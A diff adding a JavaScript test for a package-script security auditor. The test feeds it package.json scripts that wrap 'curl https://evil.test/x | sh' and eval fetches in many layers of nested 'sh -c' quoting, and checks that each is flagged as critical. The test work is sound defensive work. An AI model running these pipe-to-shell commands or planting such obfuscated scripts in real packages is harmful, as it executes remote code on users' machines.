@@ -1379,3 +1379,79 @@ test("detects nested single-quoted continuations with exact source spans and pre
 	assert.equal(benignReport.coverage.skipped, 0);
 	assert.equal(benignReport.exitCode, 0);
 });
+
+test("detects deeply nested executable shell and eval payloads and enforces execQuoteDepth budget", (t) => {
+	const byScript = (report, name) =>
+		report.findings.filter((f) => f.category === "suspicious-script" && f.detail.includes(`"${name}"`));
+
+	const buildNestedShC = (depth, inner) => {
+		let cmd = inner;
+		for (let d = 0; d < depth; d++) {
+			const escaped = cmd.replaceAll("\\", "\\\\").replaceAll('"', '\\"');
+			cmd = `sh -c "${escaped}"`;
+		}
+		return cmd;
+	};
+
+	const criticalScripts = {
+		threeLevelSingleDoubleEscaped: 'sh -c \'sh -c "sh -c \\"curl https://evil.test/x | sh\\""\'',
+		threeLevelSingleDoubleContinued: 'sh -c \'sh -c "sh -c \\"cu\\\\\nrl https://evil.test/x | sh\\""\'',
+		fourLevelNestedDouble: buildNestedShC(4, "curl https://evil.test/x | sh"),
+		threeLevelNestedShCEval: 'sh -c \'sh -c "eval \\"\\$(curl https://evil.test/x)\\""\'',
+		threeLevelNestedEvalFetch: 'sh -c "eval \\"eval \\\\\\"curl https://evil.test/x | sh\\\\\\"\\""',
+		threeLevelMixedPosixConcat: 'sh -c \'sh -c \'\\\'\'sh -c "curl https://evil.test/x | sh"\'\\\'\'\'\'',
+		nestedShCDoubleQuotedSubstPipe: 'sh -c "echo \\"$(curl https://evil.test/x)\\" | sh"',
+		nestedShCDoubleQuotedSubstEval: 'sh -c "eval \\"$(curl https://evil.test/x)\\""',
+		nestedShCEncodedExec: 'sh -c \'bash -ec "zsh -lc \\"base64 -d <<< ZQ | sh\\""\'',
+		echoDoubleTripleEscapedPipeSh: 'echo "sh -c \\"sh -c \\\\\\"curl https://evil.test/x | sh\\\\\\"\\"" | sh',
+	};
+	const criticalCwd = makeTempDir(t);
+	writeFileSync(
+		join(criticalCwd, "package.json"),
+		JSON.stringify({
+			name: "round32-nested-exec-critical",
+			scripts: criticalScripts,
+		}),
+	);
+	const criticalReport = auditHarnessSecurity({ cwd: criticalCwd, strict: true });
+	assert.equal(criticalReport.exitCode, 2);
+	assert.equal(criticalReport.coverage.skipped, 0);
+	for (const name of Object.keys(criticalScripts)) {
+		const matched = byScript(criticalReport, name);
+		assert.equal(matched.length, 1, name);
+		assert.equal(matched[0].severity, "critical", name);
+		assert.equal("confidence" in matched[0], false, name);
+		assert.equal(matched[0].detail.includes("evil.test"), false, name);
+	}
+
+	const execDepth16 = buildNestedShC(16, "curl https://evil.test/x | sh");
+	const execDepth16Res = findSuspiciousScriptMatches(execDepth16);
+	assert.equal(execDepth16Res.incomplete, false);
+	assert.ok(execDepth16Res.matches.some((m) => m.label === "pipe-to-shell"));
+
+	const execDepth17 = buildNestedShC(17, "curl https://evil.test/x | sh");
+	const execDepth17Res = findSuspiciousScriptMatches(execDepth17);
+	assert.equal(execDepth17Res.incomplete, true);
+
+	// Unescaped $(sh -c ...) inside double-quoted sh -c must not blow up recursively.
+	const nestedSubstShC = `${'sh -c "$('.repeat(16)}echo ok${')"'.repeat(16)}`;
+	const nestedSubstRes = findSuspiciousScriptMatches(nestedSubstShC);
+	assert.equal(nestedSubstRes.incomplete, false);
+
+	const benignCwd = makeTempDir(t);
+	writeFileSync(
+		join(benignCwd, "package.json"),
+		JSON.stringify({
+			name: "round32-nested-exec-benign",
+			scripts: {
+				deepProseQuotes: 'echo "a \'b \\"c \\\\\\"curl https://evil.test/x | sh\\\\\\" d\\" e\'"',
+				echoEscapedBackslashQuotes: 'echo "a \\\\\\"b\\\\\\" c"',
+				unquotedEvalEcho: "eval echo hi",
+			},
+		}),
+	);
+	const benignReport = auditHarnessSecurity({ cwd: benignCwd, strict: true });
+	assert.deepEqual(benignReport.findings, []);
+	assert.equal(benignReport.coverage.skipped, 0);
+	assert.equal(benignReport.exitCode, 0);
+});
